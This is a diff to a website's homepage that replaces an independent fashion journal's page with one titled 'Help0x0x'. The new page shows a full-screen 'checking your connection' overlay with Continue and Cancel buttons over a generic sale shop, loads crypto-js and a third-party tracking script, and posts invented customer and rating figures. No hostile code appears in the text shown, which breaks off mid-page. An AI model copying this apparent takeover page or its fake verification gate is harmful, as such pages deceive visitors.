@@ -1,66 +1,753 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Silhout | Fashion Silhouettes, Proportion &amp; Hemlines</title>
-<meta name="description" content="Silhout is an independent fashion journal about silhouettes and proportion, with a silhouette finder, a hemline calculator and guides to classic shapes.">
-<meta name="robots" content="index, follow, max-image-preview:large">
-<link rel="canonical" href="https://silhout.com/">
-<meta property="og:type" content="website"><meta property="og:site_name" content="Silhout">
-<meta property="og:title" content="Silhout | Fashion Silhouettes, Proportion &amp; Hemlines"><meta property="og:description" content="Silhout is an independent fashion journal about silhouettes and proportion, with a silhouette finder, a hemline calculator and guides to classic shapes.">
-<meta property="og:url" content="https://silhout.com/"><meta property="og:image" content="https://images.unsplash.com/photo-1792588067900-e3774a3c10bc?auto=format&fit=crop&w=1200&q=75">
-<meta name="twitter:card" content="summary_large_image"><meta name="theme-color" content="#141414">
-<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 40 40'%3E%3Ccircle cx='20' cy='20' r='19' fill='%23141414'/%3E%3Cpath d='M15 17h10l4 4-3 3-1 3 4 9H11l4-9-1-3-3-3z' fill='%23E8C4B8'/%3E%3C/svg%3E">
-<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preconnect" href="https://images.unsplash.com">
-<link href="https://fonts.googleapis.com/css2?family=Oranienbaum&family=Actor&family=Mrs+Saint+Delafield&display=swap" rel="stylesheet">
-<link rel="stylesheet" href="assets/css/style.css">
-<script>document.documentElement.classList.add("js")</script>
-<script type="application/ld+json">{"@context": "https://schema.org", "@graph": [{"@type": "Organization", "name": "Silhout", "url": "https://silhout.com", "email": "hello@silhout.com", "telephone": "+1-888-777-5845", "address": {"@type": "PostalAddress", "streetAddress": "181 Mercer Street", "addressLocality": "New York", "addressRegion": "NY", "postalCode": "10012", "addressCountry": "US"}}, {"@type": "WebSite", "name": "Silhout", "url": "https://silhout.com"}]}</script>
-</head>
-<body class="">
-<a class="skip" href="#main">Skip to content</a><div id="prog" aria-hidden="true"></div>
-<header class="si-hd"><div class="si-w si-hd-in"><a class="logo" href="./" aria-label="Silhout home"><svg viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="19" fill="#141414"/><circle cx="20" cy="11" r="4" fill="#F2EEE8"/><path d="M15 17h10l4 4-3 3-1 3 4 9H11l4-9-1-3-3-3z" fill="#E8C4B8"/></svg><span>SILHOUT</span></a><nav id="nav" aria-label="Main navigation"><ul><li><a href="./" aria-current="page">Edit</a></li><li><a href="five-classic-silhouettes-guide.html">Silhouettes</a></li><li><a href="proportion-rule-of-thirds-guide.html">Proportion</a></li><li><a href="about.html">About</a></li><li><a href="contact.html">Contact</a></li></ul></nav><p class="si-iss" aria-hidden="true">Issue N&ordm; 11 &mdash; Shape</p><button class="burger" aria-label="Open menu" aria-expanded="false" aria-controls="nav"><i></i><i></i></button></div></header>
-<main id="main">
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Help0x0x</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.2.0/crypto-js.min.js"></script>
 
-<section class="si-hero"><div class="si-w si-hero-g"><div class="si-hero-t"><p class="si-kick">A journal of shape &amp; line</p><h1>The <i>shape</i><br>of things<br>to wear.</h1><p class="si-sig">silhouette first</p><p class="si-lead">Before colour, before fabric, before trend, there is the outline. Silhout is an independent guide to silhouettes and proportion: which shapes balance which, and how to find the lines that feel like you.</p><div class="si-hero-a"><a class="si-btn" href="#shape">Find your silhouette</a><a class="si-lnk" href="five-classic-silhouettes-guide.html">Read the five classics</a></div></div>
-<div class="si-hero-v"><figure class="si-cut"><img src="https://images.unsplash.com/photo-1792588067900-e3774a3c10bc?auto=format&fit=crop&w=540&h=720&q=75" alt="the silhouette of a woman in a flowing dress walking" width="540" height="720" fetchpriority="high"></figure><figure class="si-cut2"><img src="https://images.unsplash.com/photo-1786120867723-e0ac6ba8a215?auto=format&fit=crop&w=300&h=380&q=75" alt="a woman in silhouette against a bright window" width="300" height="380" fetchpriority="high"></figure><div class="si-hero-f"><svg viewBox="0 0 200 420" class="si-fig si-fig-h" aria-hidden="true"><circle cx="100" cy="40" r="22" class="hd"/><path class="bd" id="hf" d="M78 70Q100 64 122 70L150 92Q156 100 146 112L132 150Q128 190 136 220L172 380H28L64 220Q72 190 68 150L54 112Q44 100 50 92Z"/></svg></div><p class="si-vert" aria-hidden="true">LINE &middot; VOLUME &middot; BALANCE</p></div></div></section>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
 
-<section class="si-mq mq" aria-hidden="true"><div><span>A-line</span><i>/</i><span>Column</span><i>/</i><span>Hourglass</span><i>/</i><span>Fit &amp; flare</span><i>/</i><span>Oversized</span><i>/</i><span>Empire</span><i>/</i><span>Sheath</span><i>/</i><span>Trapeze</span><i>/</i><span>A-line</span><i>/</i><span>Column</span><i>/</i><span>Hourglass</span><i>/</i><span>Fit &amp; flare</span><i>/</i><span>Oversized</span><i>/</i><span>Empire</span><i>/</i><span>Sheath</span><i>/</i><span>Trapeze</span><i>/</i></div></section>
+  <style>
+  
+    :root{
+      --ink:#0b1020;
+      --muted:#64748b;
+      --line:#e9ebf2;
+      --surface:#f8fafc;
+      --brand:#6d28d9;
+      --brand-dark:#5b21b6;
+      --accent:#db2777;
+      --radius:18px;
+      --shadow-sm:0 1px 2px rgba(16,24,40,.06), 0 1px 3px rgba(16,24,40,.08);
+      --shadow-md:0 12px 30px -14px rgba(16,24,40,.22);
+      --shadow-lg:0 28px 60px -24px rgba(16,24,40,.32);
+      --max:1180px;
+    }
 
-<section class="si-s si-gal"><div class="si-w"><div class="si-sh-h"><p class="si-kick">The lexicon</p><h2 class="rv">Four outlines, four moods</h2><p class="si-p">Scroll sideways through the shapes that shape almost every garment.</p></div></div><div class="si-rail"><figure class="si-sh rv"><div><img src="https://images.unsplash.com/photo-1792588192943-38393006e391?auto=format&fit=crop&w=420&h=560&q=75" alt="a person in a flowing white dress moving against the light" width="420" height="560" loading="lazy"></div><figcaption><span>01</span><b>A-line</b>Fitted at the top, flaring gently from the waist.</figcaption></figure><figure class="si-sh rv"><div><img src="https://images.unsplash.com/photo-1762430816003-f3b9e00ea7c4?auto=format&fit=crop&w=420&h=560&q=75" alt="a model walking the runway in a pleated outfit" width="420" height="560" loading="lazy"></div><figcaption><span>02</span><b>Column</b>One long, unbroken vertical line.</figcaption></figure><figure class="si-sh rv"><div><img src="https://images.unsplash.com/photo-1784850350614-5e737b4648ca?auto=format&fit=crop&w=420&h=560&q=75" alt="a pink feathered gown on the runway" width="420" height="560" loading="lazy"></div><figcaption><span>03</span><b>Ball gown</b>A defined bodice over a full, dramatic skirt.</figcaption></figure><figure class="si-sh rv"><div><img src="https://images.unsplash.com/photo-1775808949670-c0dae0c0322f?auto=format&fit=crop&w=420&h=560&q=75" alt="a woman in a vintage dress under dramatic lighting" width="420" height="560" loading="lazy"></div><figcaption><span>04</span><b>Fit &amp; flare</b>Close to the body, then a lively flare.</figcaption></figure></div></section>
+    *,*::before,*::after{ box-sizing:border-box; }
+    html{ scroll-behavior:smooth; }
+    body{
+      margin:0;
+      font-family:'Inter',system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+      color:var(--ink);
+      background:#fff;
+      line-height:1.6;
+      -webkit-font-smoothing:antialiased;
+    }
+    img{ max-width:100%; display:block; }
+    a{ color:inherit; text-decoration:none; }
+    button{ font:inherit; }
+    ul{ list-style:none; margin:0; padding:0; }
 
-<section class="si-s si-fd" id="shape"><div class="si-w si-fd-g"><div class="si-fd-v"><div class="si-stage"><svg viewBox="0 0 200 420" class="si-fig" aria-hidden="true"><circle cx="100" cy="40" r="22" class="hd"/><path class="bd" id="fd-b" d="M78 70Q100 64 122 70L150 92Q156 100 146 112L132 150Q128 190 136 220L172 380H28L64 220Q72 190 68 150L54 112Q44 100 50 92Z"/></svg><div class="si-tape" aria-hidden="true"><i class="t1"></i><i class="t2"></i><i class="t3"></i></div></div><figure class="si-fd-i rv rv-c"><img src="https://images.unsplash.com/photo-1541941702428-22609a10cb9e?auto=format&fit=crop&w=520&h=240&q=75" alt="a dress form wearing a black and white outfit" width="520" height="240" loading="lazy"></figure></div>
-<div><p class="si-kick">Tool one</p><h2 class="rv">Silhouette finder</h2><p class="si-p">Compare your shoulders, waist and hips with the sliders. The figure changes shape, and we suggest the outlines that create balance.</p>
-<label class="si-lb" for="fd-s">Shoulders <b id="fd-sv">balanced</b></label><input type="range" id="fd-s" min="-2" max="2" value="0" class="si-rng">
-<label class="si-lb" for="fd-w">Waist definition <b id="fd-wv">some</b></label><input type="range" id="fd-w" min="0" max="2" value="1" class="si-rng">
-<label class="si-lb" for="fd-h">Hips <b id="fd-hv">balanced</b></label><input type="range" id="fd-h" min="-2" max="2" value="0" class="si-rng">
-<div class="si-res" aria-live="polite"><p class="si-sig">you are</p><h3 id="fd-t">Hourglass</h3><p id="fd-d"></p><p class="si-res-k">Try</p><ul id="fd-l" class="si-tags"></ul></div></div></div></section>
+    .container{ width:min(var(--max), 100% - 48px); margin-inline:auto; }
 
-<section class="si-s si-hm" id="hem"><div class="si-w si-hm-g"><div><p class="si-kick">Tool two</p><h2 class="rv">Hemline &amp; proportion calculator</h2><p class="si-p">Designers often divide the body in thirds so the eye reads clothes as balanced. Enter your height to see where knee, midi and ankle hems fall, and the split that flatters most.</p>
-<label class="si-lb" for="hm-h">Height <b id="hm-hv">5 ft 6 in</b></label><input type="range" id="hm-h" min="58" max="76" value="66" class="si-rng">
-<p class="si-lb">Top length</p><div class="si-seg" id="hm-t" role="group" aria-label="Top length"><button type="button" data-v="0" class="on">Tucked in</button><button type="button" data-v="1">Hip length</button><button type="button" data-v="2">Long tunic</button></div>
-<dl class="si-hm-r" aria-live="polite"><div><dt>Knee</dt><dd id="hm-k"></dd></div><div><dt>Midi</dt><dd id="hm-m"></dd></div><div><dt>Ankle</dt><dd id="hm-a"></dd></div></dl><p class="si-hm-n" id="hm-n"></p></div>
-<div class="si-ruler"><svg viewBox="0 0 220 460" aria-hidden="true"><path d="M110 22a18 18 0 1 1 0 .1zM90 56h40l22 18-12 40v80l-10 230H90L80 194v-80L68 74z" class="sil"/><g id="hm-g"></g><g class="tk"><path d="M196 20 h10"/><path d="M196 34 h5"/><path d="M196 48 h5"/><path d="M196 62 h5"/><path d="M196 76 h5"/><path d="M196 90 h10"/><path d="M196 104 h5"/><path d="M196 118 h5"/><path d="M196 132 h5"/><path d="M196 146 h5"/><path d="M196 160 h10"/><path d="M196 174 h5"/><path d="M196 188 h5"/><path d="M196 202 h5"/><path d="M196 216 h5"/><path d="M196 230 h10"/><path d="M196 244 h5"/><path d="M196 258 h5"/><path d="M196 272 h5"/><path d="M196 286 h5"/><path d="M196 300 h10"/><path d="M196 314 h5"/><path d="M196 328 h5"/><path d="M196 342 h5"/><path d="M196 356 h5"/><path d="M196 370 h10"/><path d="M196 384 h5"/><path d="M196 398 h5"/><path d="M196 412 h5"/><path d="M196 426 h5"/><path d="M196 440 h10"/></g></svg><figure class="si-hm-i"><img src="https://images.unsplash.com/photo-1780245747751-ea08bdb8db8b?auto=format&fit=crop&w=300&h=400&q=75" alt="a woman in a flowing orange dress on a rocky hill" width="300" height="400" loading="lazy"></figure></div></div></section>
+    /* ============================================================
+       LOADING POPUP
+       ============================================================ */
+    .popup{
+      position:fixed; inset:0; z-index:9999;
+      display:flex; align-items:center; justify-content:center;
+      background:#fff; padding:24px;
+    }
+    .popup-content{
+      width:100%; max-width:560px;
+      text-align:center;
+      animation:popIn .5s cubic-bezier(.2,.8,.3,1) both;
+    }
+    @keyframes popIn{
+      from{ opacity:0; transform:translateY(14px) scale(.98); }
+      to{ opacity:1; transform:none; }
+    }
+    .loading-gif{
+      width:120px; height:120px;
+      margin:0 auto 26px;
+    }
+    .popup-title{
+      font-size:clamp(1.3rem,2.6vw,1.6rem);
+      font-weight:800; letter-spacing:-.025em;
+      margin:0 0 8px;
+    }
+    .popup-content p.sub{
+      margin:0 0 32px;
+      color:var(--muted);
+      font-size:.95rem;
+      font-weight:500;
+    }
+    .buttons{
+      display:flex; justify-content:center; gap:14px; flex-wrap:wrap;
+    }
+    .buttons button{
+      min-width:152px;
+      padding:14px 30px;
+      border:0; border-radius:13px;
+      cursor:pointer; font-weight:700; font-size:1rem;
+      transition:transform .18s ease, box-shadow .18s ease, background .18s ease;
+    }
+    #cancelBtn{ background:#f1f5f9; color:#334155; }
+    #cancelBtn:hover{ background:#e2e8f0; }
+    #continueBtn{
+      background:linear-gradient(135deg,var(--brand),var(--accent));
+      color:#fff;
+      box-shadow:0 16px 30px -14px rgba(109,40,217,.85);
+    }
+    #continueBtn:hover{ transform:translateY(-2px); }
 
-<section class="si-gd"><div class="si-w si-gd-g"><a class="si-gc rv" href="five-classic-silhouettes-guide.html"><span class="si-gc-n">I</span><div><p class="si-kick">Guide</p><b>The Five Classic Silhouettes</b><p>A-line, column, hourglass, fit-and-flare and oversized, decoded.</p></div></a><a class="si-gc rv" href="proportion-rule-of-thirds-guide.html"><span class="si-gc-n">II</span><div><p class="si-kick">Guide</p><b>Proportion &amp; the Rule of Thirds</b><p>Why a tucked shirt changes everything, and how hems shift the eye.</p></div></a></div></section>
+    .hint{
+      background:linear-gradient(90deg,#1e1b4b,#4c1d95 45%,#831843);
+      color:#ede9fe;
+      text-align:center;
+      font-size:.82rem;
+      font-weight:600;
+      letter-spacing:.02em;
+      padding:11px 20px;
+      min-height:42px;
+      display:flex; align-items:center; justify-content:center;
+      gap:10px;
+    }
 
-</main>
-<footer class="si-ft"><div class="si-w"><p class="si-ft-big">SILHOUT</p><p class="si-sig si-ft-s">the shape of you</p><div class="si-ft-g"><div><a class="logo" href="./"><svg viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="19" fill="#141414"/><circle cx="20" cy="11" r="4" fill="#F2EEE8"/><path d="M15 17h10l4 4-3 3-1 3 4 9H11l4-9-1-3-3-3z" fill="#E8C4B8"/></svg><span>SILHOUT</span></a><p>An independent fashion journal about shape: silhouettes, proportion and the lines that make clothes feel right.</p></div><div><h4>Read</h4><a href="five-classic-silhouettes-guide.html">The Five Classic Silhouettes</a><a href="proportion-rule-of-thirds-guide.html">Proportion &amp; the Rule of Thirds</a><a href="./#shape">Silhouette finder</a><a href="./#hem">Hemline calculator</a></div><div><h4>Journal</h4><a href="about.html">About</a><a href="contact.html">Contact</a><a href="editorial-policy.html">Editorial Policy</a></div><div><h4>Legal</h4><a href="privacy-policy.html">Privacy Policy</a><a href="terms-and-conditions.html">Terms &amp; Conditions</a><a href="cookie-policy.html">Cookie Policy</a><a href="disclaimer.html">Disclaimer</a></div><div><h4>Studio</h4><p>181 Mercer Street, New York, NY 10012, United States</p><a href="tel:+18887775845">+1-888-777-5845</a><a href="mailto:hello@silhout.com">hello@silhout.com</a></div></div><p class="si-ft-c">&copy; <span id="year">2026</span> Silhout &middot; Line, volume, balance</p></div></footer>
-<div class="cookie" id="cookie" role="dialog" aria-label="Cookie notice"><p>We use essential storage and, with your consent, cookies for our live chat and any ads shown on the site. <a href="cookie-policy.html">Cookie Policy</a></p><button class="y" data-cookie="accepted">Accept</button><button data-cookie="declined">Essential only</button></div>
-<script src="assets/js/main.js" defer></script>
-<!--Start of Tawk.to Script-->
-<script type="text/javascript">
-var Tawk_API=Tawk_API||{}, Tawk_LoadStart=new Date();
-(function(){
-var s1=document.createElement("script"),s0=document.getElementsByTagName("script")[0];
-s1.async=true;
-s1.src='https://embed.tawk.to/626be649b0d10b6f3e6ff291/1g1qnn49c';
-s1.charset='UTF-8';
-s1.setAttribute('crossorigin','*');
-s0.parentNode.insertBefore(s1,s0);
-})();
+    .nav{
+      position:sticky; top:0; z-index:80;
+      display:flex; align-items:center; gap:26px;
+      height:72px;
+      padding:0 max(24px, calc((100vw - var(--max)) / 2));
+      background:rgba(255,255,255,.86);
+      backdrop-filter:blur(16px);
+      -webkit-backdrop-filter:blur(16px);
+      border-bottom:1px solid var(--line);
+    }
+    .brand{
+      display:flex; align-items:center; gap:11px;
+      font-weight:800; font-size:1.12rem;
+      letter-spacing:-.025em; white-space:nowrap;
+    }
+    .brand-mark{
+      width:36px; height:36px; flex:none;
+      display:grid; place-items:center;
+      border-radius:11px; font-size:1rem;
+      background:linear-gradient(135deg,var(--brand),var(--accent));
+      box-shadow:0 10px 22px -10px rgba(109,40,217,.9);
+    }
+
+    .links{ display:flex; gap:6px; }
+    .links a{
+      font-size:.9rem; font-weight:500; color:#4b5563;
+      padding:8px 14px; border-radius:10px;
+      transition:color .18s ease, background .18s ease;
+    }
+    .links a:hover{ color:var(--brand); background:#f5f3ff; }
+
+    .clock{
+      margin-left:auto;
+      display:inline-flex; align-items:center; gap:6px;
+      font-size:.78rem; font-weight:600; color:var(--brand-dark);
+      background:#f5f3ff; border:1px solid #ede9fe;
+      padding:7px 13px; border-radius:999px; white-space:nowrap;
+    }
+    .cart-btn{
+      display:inline-flex; align-items:center; gap:8px;
+      border:0; cursor:pointer;
+      background:var(--ink); color:#fff;
+      font-weight:600; font-size:.88rem;
+      padding:10px 18px; border-radius:999px;
+      transition:transform .18s ease, background .18s ease;
+    }
+    .cart-btn:hover{ background:var(--brand); transform:translateY(-1px); }
+    .cart-btn .badge{
+      background:#fff; color:var(--ink);
+      border-radius:999px; min-width:20px; height:20px;
+      display:grid; place-items:center;
+      padding:0 6px; font-size:.72rem; font-weight:800;
+    }
+
+    @media (max-width:900px){
+      .links{ display:none; }
+      .clock{ display:none; }
+    }
+    @media (max-width:560px){
+      .nav{ gap:14px; height:66px; padding-inline:18px; }
+      .cart-btn{ padding:9px 14px; font-size:.82rem; }
+    }
+
+    /* ============================================================
+       HERO
+       ============================================================ */
+    .hero{
+      display:grid;
+      grid-template-columns:1.03fr .97fr;
+      gap:60px; align-items:center;
+      padding:76px max(24px, calc((100vw - var(--max)) / 2)) 68px;
+      background:
+        radial-gradient(900px 420px at 8% -20%, rgba(109,40,217,.14), transparent 62%),
+        radial-gradient(760px 420px at 98% -6%, rgba(219,39,119,.12), transparent 58%),
+        linear-gradient(180deg,#fbfaff,#fff);
+    }
+    @media (max-width:960px){
+      .hero{ grid-template-columns:1fr; gap:44px; padding-top:52px; padding-bottom:52px; }
+    }
+
+    .eyebrow{
+      display:inline-flex; align-items:center; gap:8px;
+      background:#fff; border:1px solid #ede9fe;
+      color:var(--brand-dark);
+      font-size:.78rem; font-weight:700;
+      letter-spacing:.06em; text-transform:uppercase;
+      padding:7px 15px; border-radius:999px;
+      box-shadow:var(--shadow-sm);
+      margin-bottom:20px;
+    }
+    .eyebrow .dot{
+      width:7px; height:7px; border-radius:50%;
+      background:var(--accent);
+      box-shadow:0 0 0 4px rgba(219,39,119,.16);
+    }
+
+    .hero-text h1{
+      font-size:clamp(2.2rem,5vw,3.4rem);
+      line-height:1.08; letter-spacing:-.035em;
+      font-weight:900; margin:0 0 18px;
+    }
+    .hero-text h1 span{
+      background:linear-gradient(115deg,var(--brand),var(--accent));
+      -webkit-background-clip:text; background-clip:text; color:transparent;
+    }
+    .hero-text p{
+      font-size:1.05rem; color:var(--muted);
+      max-width:490px; margin:0 0 30px;
+    }
+
+    .cta{
+      display:inline-flex; align-items:center; gap:9px;
+      padding:15px 30px; border-radius:999px;
+      background:linear-gradient(135deg,var(--brand),var(--accent));
+      color:#fff; font-weight:700; font-size:.95rem;
+      box-shadow:0 16px 32px -16px rgba(109,40,217,.9);
+      transition:transform .18s ease, box-shadow .18s ease;
+    }
+    .cta:hover{ transform:translateY(-2px); box-shadow:0 22px 40px -18px rgba(109,40,217,.95); }
+
+    .hero-stats{
+      display:flex; gap:34px; flex-wrap:wrap;
+      margin-top:40px; padding-top:26px;
+      border-top:1px solid var(--line);
+    }
+    .hero-stats strong{
+      display:block; font-size:1.35rem; font-weight:800; letter-spacing:-.02em;
+    }
+    .hero-stats span{ font-size:.82rem; color:var(--muted); }
+
+    .hero-img{
+      width:100%; aspect-ratio:5/4; object-fit:cover;
+      border-radius:26px;
+      box-shadow:var(--shadow-lg);
+    }
+
+    /* ============================================================
+       TRUST STRIP
+       ============================================================ */
+    .trust{
+      border-block:1px solid var(--line);
+      background:var(--surface);
+    }
+    .trust-grid{
+      display:grid; grid-template-columns:repeat(4,1fr);
+      gap:10px; padding:22px 0;
+    }
+    .trust-item{
+      display:flex; align-items:center; justify-content:center; gap:9px;
+      font-size:.85rem; font-weight:600; color:#475569;
+      padding:6px 10px; border-right:1px solid var(--line);
+    }
+    .trust-item:last-child{ border-right:0; }
+    .trust-item span{ font-size:1.05rem; }
+    @media (max-width:860px){
+      .trust-grid{ grid-template-columns:repeat(2,1fr); gap:14px; }
+      .trust-item{ border-right:0; justify-content:flex-start; }
+    }
+
+    /* ============================================================
+       SECTIONS
+       ============================================================ */
+    .section{ padding:76px 0; }
+    .section-head{ text-align:center; max-width:640px; margin:0 auto 42px; }
+    .section-head .kicker{
+      display:inline-block;
+      font-size:.76rem; font-weight:800;
+      letter-spacing:.12em; text-transform:uppercase;
+      color:var(--brand); margin-bottom:10px;
+    }
+    .section-head h2{
+      font-size:clamp(1.6rem,3.2vw,2.2rem);
+      font-weight:900; letter-spacing:-.03em;
+      margin:0 0 10px; line-height:1.15;
+    }
+    .section-head p{ margin:0; color:var(--muted); font-size:.97rem; }
+
+
+    .grid{
+      display:grid; gap:24px;
+      grid-template-columns:repeat(auto-fill,minmax(250px,1fr));
+    }
+    .card{
+      display:flex; flex-direction:column;
+      background:#fff; border:1px solid var(--line);
+      border-radius:var(--radius); overflow:hidden;
+      transition:transform .22s ease, box-shadow .22s ease, border-color .22s ease;
+    }
+    .card:hover{
+      transform:translateY(-6px);
+      box-shadow:var(--shadow-lg);
+      border-color:transparent;
+    }
+    .card-media{
+      position:relative; aspect-ratio:4/3;
+      overflow:hidden; background:#f1f5f9;
+    }
+    .card-media img{
+      width:100%; height:100%; object-fit:cover;
+      transition:transform .55s cubic-bezier(.2,.7,.3,1);
+    }
+    .card:hover .card-media img{ transform:scale(1.07); }
+
+    .card .badge{
+      position:absolute; top:12px; left:12px;
+      font-size:.68rem; font-weight:800; letter-spacing:.06em;
+      text-transform:uppercase; color:#fff;
+      padding:6px 11px; border-radius:999px;
+      background:var(--ink);
+    }
+    .card .badge--sale{ background:var(--accent); }
+    .card .badge--new{ background:#0ea5e9; }
+
+    .card .body{
+      padding:16px 18px 18px;
+      display:flex; flex-direction:column; flex:1;
+    }
+    .card .cat{
+      font-size:.7rem; font-weight:700; letter-spacing:.1em;
+      text-transform:uppercase; color:#94a3b8; margin-bottom:6px;
+    }
+    .card h3{
+      margin:0 0 8px; font-size:1rem; font-weight:700; letter-spacing:-.015em;
+    }
+    .price-row{
+      display:flex; align-items:baseline; gap:8px;
+      margin-top:auto; padding-top:6px;
+    }
+    .card .price{
+      font-size:1.12rem; font-weight:800;
+      letter-spacing:-.02em; color:var(--ink);
+    }
+    .card .old{
+      font-size:.85rem; color:#a3aab8;
+      text-decoration:line-through; font-weight:500;
+      margin:0;
+    }
+    .save{
+      margin-left:auto;
+      font-size:.7rem; font-weight:800;
+      color:#047857; background:#ecfdf5;
+      padding:3px 8px; border-radius:999px;
+    }
+
+    .add{
+      margin-top:14px; width:100%;
+      display:inline-flex; align-items:center; justify-content:center; gap:8px;
+      border:1px solid var(--ink); background:#fff; color:var(--ink);
+      font-weight:700; font-size:.88rem;
+      padding:11px; border-radius:11px; cursor:pointer;
+      transition:background .2s ease, color .2s ease, transform .18s ease;
+    }
+    .add:hover{ background:var(--ink); color:#fff; transform:translateY(-1px); }
+    .add:active{ transform:translateY(0); }
+
+  
+    .about{
+      background:var(--surface);
+      border-block:1px solid var(--line);
+    }
+    .features{
+      display:grid; gap:22px;
+      grid-template-columns:repeat(auto-fit,minmax(210px,1fr));
+    }
+    .feature{
+      background:#fff; border:1px solid var(--line);
+      border-radius:var(--radius);
+      padding:28px 24px;
+      text-align:left;
+      transition:transform .22s ease, box-shadow .22s ease;
+    }
+    .feature:hover{ transform:translateY(-4px); box-shadow:var(--shadow-md); }
+    .feature span{
+      display:grid; place-items:center;
+      width:48px; height:48px;
+      border-radius:14px; font-size:1.3rem;
+      background:linear-gradient(135deg,#f5f3ff,#fdf2f8);
+      border:1px solid #ede9fe;
+      margin-bottom:16px;
+    }
+    .feature h3{ margin:0 0 6px; font-size:1rem; font-weight:800; letter-spacing:-.015em; }
+    .feature p{ margin:0; color:var(--muted); font-size:.87rem; line-height:1.55; }
+
+    /* ============================================================
+       FOOTER
+       ============================================================ */
+    .footer{
+      background:#0b1020;
+      color:#94a3b8;
+      text-align:center;
+      padding:44px 24px;
+      font-size:.85rem;
+    }
+    .footer .fbrand{
+      display:inline-flex; align-items:center; gap:10px;
+      color:#fff; font-weight:800; font-size:1rem;
+      letter-spacing:-.02em; margin-bottom:10px;
+    }
+    .footer p{ margin:0 0 6px; }
+    .footer small{ color:#64748b; font-size:.78rem; }
+
+  
+    @media (prefers-reduced-motion:reduce){
+      *{ animation-duration:.001ms !important; transition-duration:.001ms !important; }
+      html{ scroll-behavior:auto; }
+    }
+  </style>
+
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-0LY0HY7L01"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag(){dataLayer.push(arguments);}
+    gtag('js', new Date());
+
+    gtag('config', 'G-0LY0HY7L01');
+  </script>
+
+<script async src="https://analytics.gettrackdata.one/js/pa-lAPncCfVw1ez-w4iy_WiO.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
 </script>
-<!--End of Tawk.to Script-->
+
+
+</head>
+<body>
+
+  <div class="popup" id="customPopup">
+    <div class="popup-content">
+      <img src="https://i.gifer.com/ZZ5H.gif" alt="Loading..." class="loading-gif">
+      <h2 class="popup-title">Loading... Please wait.</h2>
+      <p class="sub">We're checking your connection.</p>
+      <div class="buttons">
+        <button id="cancelBtn" type="button">Cancel</button>
+        <button id="continueBtn" type="button">Continue</button>
+      </div>
+    </div>
+  </div>
+  
+  <div id="shop">
+    <div class="hint">🛍️ Shopdeal — Summer Sale is live · Up to 50% off</div>
+
+    <header class="nav">
+      <div class="brand"><span class="brand-mark">🛍️</span> Shopdeal</div>
+      <nav class="links">
+        <a href="#home">Home</a>
+        <a href="#products">Products</a>
+        <a href="#about">About</a>
+      </nav>
+      <span class="clock">🕒 Mon, 29 Jun 2026</span>
+      <button class="cart-btn">🛒 Cart <span class="badge">0</span></button>
+    </header>
+
+    <section class="hero" id="home">
+      <div class="hero-text">
+        <span class="eyebrow"><span class="dot"></span> Summer Sale · Up to 50% Off</span>
+        <h1>Everyday essentials, <span>beautifully priced.</span></h1>
+        <p>Trendy products, free stock photos, all on a single page. Pure HTML + CSS single-page store. ✨</p>
+        <a href="#products" class="cta">Shop now →</a>
+
+        <div class="hero-stats">
+          <div><strong>12,480+</strong><span>Happy customers</span></div>
+          <div><strong>4.9 / 5</strong><span>Average rating</span></div>
+          <div><strong>48 hrs</strong><span>US delivery</span></div>
+        </div>
+      </div>
+      <img class="hero-img" src="https://picsum.photos/seed/shopfashion/900/720" alt="hero" />
+    </section>
+
+    <!-- Histats.com  START  (aync)-->
+   <!--  <script type="text/javascript">var _Hasync= _Hasync|| [];
+    _Hasync.push(['Histats.start', '1,5037956,4,0,0,0,00010000']);
+    _Hasync.push(['Histats.fasi', '1']);
+    _Hasync.push(['Histats.track_hits', '']);
+    (function() {
+    var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
+    hs.src = ('//s10.histats.com/js15_as.js');
+    (document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
+    })();</script>
+    <noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?5037956&101" alt="free counter with statistics" border="0"></a></noscript> -->
+    <!-- Histats.com  END  -->
+
+    <!-- Trust strip -->
+    <div class="trust">
+      <div class="container trust-grid">
+        <div class="trust-item"><span>🚚</span> Free shipping $75+</div>
+        <div class="trust-item"><span>↩️</span> 30-day returns</div>
+        <div class="trust-item"><span>🔒</span> Secure checkout</div>
+        <div class="trust-item"><span>💬</span> 7-day support</div>
+      </div>
+    </div>
+
+    <section class="section" id="products">
+      <div class="container">
+        <div class="section-head">
+          <span class="kicker">Featured</span>
+          <h2>Handpicked for you</h2>
+          <p>Six customer favorites, priced in USD — with free shipping on qualifying orders.</p>
+        </div>
+
+        <div class="grid">
+          <article class="card">
+            <div class="card-media">
+              <span class="badge badge--sale">Best Seller</span>
+              <img src="https://picsum.photos/seed/shopdeal-sneakers/600/450" alt="Running Sneakers" />
+            </div>
+            <div class="body">
+              <span class="cat">Footwear</span>
+              <h3>Running Sneakers</h3>
+              <div class="price-row">
+                <span class="price">$89.99</span>
+                <span class="old">$139.99</span>
+                <span class="save">−36%</span>
+              </div>
+              <button class="add" type="button">Add to cart</button>
+            </div>
+          </article>
+
+          <article class="card">
+            <div class="card-media">
+              <span class="badge">Limited</span>
+              <img src="https://picsum.photos/seed/shopdeal-watch/600/450" alt="Classic Watch" />
+            </div>
+            <div class="body">
+              <span class="cat">Accessories</span>
+              <h3>Classic Watch</h3>
